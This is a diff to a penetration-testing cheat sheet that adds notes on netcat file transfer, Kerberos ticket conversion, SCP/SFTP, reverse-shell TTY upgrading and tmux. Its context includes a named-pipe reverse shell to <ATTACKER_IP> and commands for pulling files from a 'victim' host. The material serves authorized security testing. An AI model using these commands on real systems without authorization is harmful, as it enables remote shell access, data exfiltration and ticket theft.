@@ -32,6 +32,18 @@ nc <RHOST> <RPORT> < <FILE>                                                     
 mkfifo /tmp/backpipe;cat /tmp/backpipe|bash -i 2>&1|nc <ATTACKER_IP> 1337 > /tmp/backpipe    # named-pipe reverse shell
 ```
 
+For a one-way file copy, start the receiver first and redirect its output to a file. Example: receiver runs `nc -nlvp 8080 > capture.pcap`; sender runs `nc -nv <RECEIVER_IP> 8080 < capture.pcap`. Netcat sends plaintext, so use an encrypted transfer such as SFTP/SCP or HTTPS when confidentiality matters. `curl -T <FILE> https://<HOST>/<PATH>` sends an HTTP PUT when the server accepts it; verify TLS and that the endpoint is authorized to receive the file.
+
+To pull a file from a Windows victim, the victim can listen with its file connected to standard input, while the tester connects and saves the stream:
+
+```cmd
+C:\Tools\nc.exe -nvlp <PORT> < C:\Path\to\capture.pcap
+```
+
+```bash
+nc -nv <VICTIM_IP> <PORT> > capture.pcap
+```
+
 ### Impacket SMB
 ```bash
 sudo impacket-smbserver <SHARE> ./                # serve current directory over SMB
@@ -81,8 +93,10 @@ impacket-getTGT <DOMAIN>/<USERNAME>:'<PASSWORD>'    # request TGT with password
 klist                                               # list cached Kerberos tickets
 kinit <USERNAME>@<REALM>                            # request Kerberos ticket interactively
 export KRB5CCNAME=<FILE>.ccache                     # point tools at a ccache file
-export KRB5CCNAME='realpath <FILE>.ccache'          # point tools at absolute ccache path
+export KRB5CCNAME="$(realpath <FILE>.ccache)"      # point tools at absolute ccache path
 ```
+
+Windows tools commonly use `.kirbi`; Linux Impacket/MIT Kerberos tools commonly use `.ccache`. Convert between formats with Impacket's `impacket-ticketConverter`, then load the ticket into the appropriate cache/session (`KRB5CCNAME` on Linux or a ticket-injection tool on Windows). Confirm the active ticket with `klist` and protect ticket files like credentials.
 
 ### Config: /etc/krb5.conf
 ```ini
@@ -107,7 +121,7 @@ export KRB5CCNAME='realpath <FILE>.ccache'          # point tools at absolute cc
 # kirbi to ccache
 base64 -d <USERNAME>.kirbi.b64 > <USERNAME>.kirbi              # decode base64 kirbi ticket
 impacket-ticketConverter <USERNAME>.kirbi <USERNAME>.ccache    # convert kirbi to ccache
-export KRB5CCNAME=`realpath <USERNAME>.ccache`                 # use converted ccache for Kerberos tools
+export KRB5CCNAME="$(realpath <USERNAME>.ccache)"              # use converted ccache for Kerberos tools
 
 # ccache to kirbi
 impacket-ticketConverter <USERNAME>.ccache <USERNAME>.kirbi    # convert ccache to kirbi
@@ -146,17 +160,26 @@ mget *        # download matching SMB files
 
 ```bash
 ssh user@<RHOST> -oKexAlgorithms=+diffie-hellman-group1-sha1    # connect to legacy SSH key exchange
+scp <FILE> <USERNAME>@<RHOST>:<REMOTE_PATH>                     # copy a file over SSH
+sftp <USERNAME>@<RHOST>                                         # open an encrypted file-transfer session
 ```
+
+SFTP and SCP protect transfer contents in transit through SSH. For HTTPS PUT, use `curl -T <FILE> https://<HOST>/<PATH>` only when the authorized server endpoint accepts uploads; verify the TLS certificate rather than disabling certificate checks.
 
 ## Upgrading Shells
 
 ```bash
 python3 -c 'import pty;pty.spawn("/bin/bash")'    # spawn interactive bash PTY
-# Then: ctrl+z → stty raw -echo → fg → enter → enter
-export XTERM=xterm    # set terminal type for upgraded shell
+# Suspend the shell with Ctrl-Z, then run this on the local terminal:
+stty raw -echo; fg
+# Press Enter; in the remote PTY, set its terminal type and size:
+reset
+export SHELL=/bin/bash TERM=xterm-256color
+stty rows 40 columns 120
+# If the local terminal is left in raw mode after disconnecting: stty sane; reset
 
 # Alternative
-stty raw -echo; fg; ls; export SHELL=/bin/bash; export TERM=screen; stty rows 38 columns 116; reset;    # fully stabilize TTY
+stty raw -echo; fg; reset; export SHELL=/bin/bash; export TERM=xterm-256color; stty rows 40 columns 120    # finish PTY setup after resuming
 
 # Script method
 script -q /dev/null -c bash    # spawn shell through script PTY
@@ -165,6 +188,14 @@ script -q /dev/null -c bash    # spawn shell through script PTY
 ## Tmux
 
 ```bash
+tmux new -s <SESSION>    # create a named terminal session
+# Ctrl-b then d: detach and leave the session running
+tmux attach -t <SESSION> # reattach later
+
+screen -S <SESSION>      # screen alternative
+# Ctrl-a then d: detach
+screen -r <SESSION>      # reattach
+
 ctrl b + w    # show windows
 ctrl + "            # split horizontal
 ctrl + %      # split vertical
